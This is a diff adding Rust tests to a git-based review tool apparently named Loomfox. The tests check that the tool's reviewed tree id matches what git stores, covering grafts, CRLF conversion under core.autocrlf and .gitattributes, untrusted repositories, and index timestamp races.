+        let repo = dir.path().join("repo");
+        run(&repo, &["commit", "-q", "--allow-empty", "-m", "Two"]);
+        let (first, second) = (commit_of(&repo, "HEAD~1").unwrap(), commit_of(&repo, "HEAD").unwrap());
+        std::fs::create_dir_all(repo.join(".git/info")).unwrap();
+        std::fs::write(repo.join(".git/info/grafts"), format!("{second}\n")).unwrap();
+        assert!(run(&repo, &["rev-list", "--parents", "-n", "1", "HEAD"]).split_whitespace().count() == 1, "plain git takes the graft");
+        assert_eq!(parents_of(&repo, &second), Some(vec![first]));
+    }
+
+    /// The bug: a file was hashed as its raw bytes, so with core.autocrlf on (as on Windows) a
+    /// CRLF file went in the reviewed tree with its CRs while `git add` stores it with LF, and a
+    /// merge of exactly what was reviewed was refused as changed.
+    #[test]
+    fn a_crlf_file_has_the_bytes_git_add_stores() {
+        let dir = project_with_repo();
+        let repo = dir.path().join("repo");
+        // Trusted, so the work tree's `.gitattributes` counts, as for plain git.
+        assert!(trusted(&repo));
+        run(&repo, &["config", "core.autocrlf", "true"]);
+        std::fs::write(repo.join("notes.md"), "one\r\ntwo\r\n").unwrap();
+        std::fs::write(repo.join("data.bin"), b"a\r\n\0b\r\n").unwrap();
+        let reviewed = work_tree_id(&repo).unwrap();
+        run(&repo, &["add", "-A"]);
+        run(&repo, &["commit", "-qm", "all"]);
+        assert_eq!(run(&repo, &["rev-parse", "HEAD^{tree}"]).trim(), reviewed);
+        assert_eq!(run(&repo, &["cat-file", "blob", "HEAD:notes.md"]), "one\ntwo\n", "stored with LF");
+        // And `.gitattributes` saying so, with core.autocrlf off.
+        run(&repo, &["config", "core.autocrlf", "false"]);
+        std::fs::write(repo.join(".gitattributes"), "*.txt text eol=lf\n").unwrap();
+        std::fs::write(repo.join("readme.txt"), "a\r\nb\r\n").unwrap();
+        let reviewed = work_tree_id(&repo).unwrap();
+        run(&repo, &["add", "-A"]);
+        run(&repo, &["commit", "-qm", "attributes"]);
+        assert_eq!(run(&repo, &["rev-parse", "HEAD^{tree}"]).trim(), reviewed);
+    }
+
+    /// A repository that isn't trusted reads no `.gitattributes` ([`untrusted_overrides`]): the
+    /// reviewed tree is what Loomfox's own commit there stores, CRs kept.
+    #[test]
+    fn an_untrusted_repositorys_attributes_count_for_neither_the_review_nor_the_commit() {
+        let dir = project_with_repo();
+        let repo = dir.path().join("repo");
+        untrust(&repo).unwrap();
+        assert!(!trusted(&repo));
+        run(&repo, &["config", "core.autocrlf", "false"]);
+        std::fs::write(repo.join(".gitattributes"), "*.txt text eol=lf\n").unwrap();
+        std::fs::write(repo.join("readme.txt"), "a\r\nb\r\n").unwrap();
+        let reviewed = work_tree_id(&repo).unwrap();
+        commit_all(&repo, "attributes").unwrap();
+        assert_eq!(run(&repo, &["rev-parse", "HEAD^{tree}"]).trim(), reviewed);
+        assert_eq!(run(&repo, &["cat-file", "blob", "HEAD:readme.txt"]), "a\r\nb\r\n");
+    }
+
+    /// The bug: the index's copy got a new time, so a file written in the same clock tick as
+    /// the index (Linux file times move in ticks of a few ms), which `git add` reads again as
+    /// git can't trust its record, was taken from the record here: with core.autocrlf just
+    /// turned off, `git add` stored the file's CRLF bytes while the reviewed tree kept the LF.
+    #[test]
+    fn a_file_as_new_as_the_index_is_read_again_as_git_add_does() {
+        let dir = project_with_repo();
+        let repo = dir.path().join("repo");
+        assert!(trusted(&repo));
+        run(&repo, &["config", "core.autocrlf", "true"]);
+        std::fs::write(repo.join("notes.md"), "one\r\ntwo\r\n").unwrap();
+        run(&repo, &["add", "-A"]);
+        run(&repo, &["commit", "-qm", "notes"]);
+        run(&repo, &["config", "core.autocrlf", "false"]);
+        // The index written in the second the file was (git compares whole seconds), and the
+        // review a second or more later.
+        let made = std::fs::metadata(repo.join("notes.md")).unwrap().modified().unwrap();
+        std::fs::File::options().write(true).open(repo.join(".git/index")).unwrap().set_modified(made).unwrap();
+        std::thread::sleep(std::time::Duration::from_millis(1100));
+        let reviewed = work_tree_id(&repo).unwrap();
+        run(&repo, &["add", "-A"]);
+        run(&repo, &["commit", "-qm", "again", "--allow-empty"]);
+        assert_eq!(run(&repo, &["cat-file", "blob", "HEAD:notes.md"]), "one\r\ntwo\r\n", "git add read it again");
+        assert_eq!(run(&repo, &["rev-parse", "HEAD^{tree}"]).trim(), reviewed);
     }
 
     #[test]
